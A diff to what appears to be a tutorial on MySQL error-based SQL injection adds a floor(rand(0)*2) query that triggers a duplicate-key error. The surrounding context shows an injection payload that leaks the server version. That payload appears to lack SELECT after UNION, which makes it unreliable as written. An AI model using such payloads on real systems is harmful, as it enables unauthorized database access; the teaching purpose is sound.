@@ -47,6 +47,9 @@ On MySQL: A way to raise an error is to use this kind of query:
 You can try to change some part of the query to understand what is important.
 Here we took information_schema.tables because it needs a big table to raise the error.
 
+To feel it a little bit more, here is another query which will raise the same error:
+> `SELECT COUNT(*),floor(rand(0)*2)x FROM information_schema.tables GROUP BY x;`
+
 Example of injection:
 > `1' UNION NULL,concat_ws(0x3a,version(),floor(rand(0)*2))x FROM information_schema.tables GROUP BY x HAVING MIN(x) -- `
 
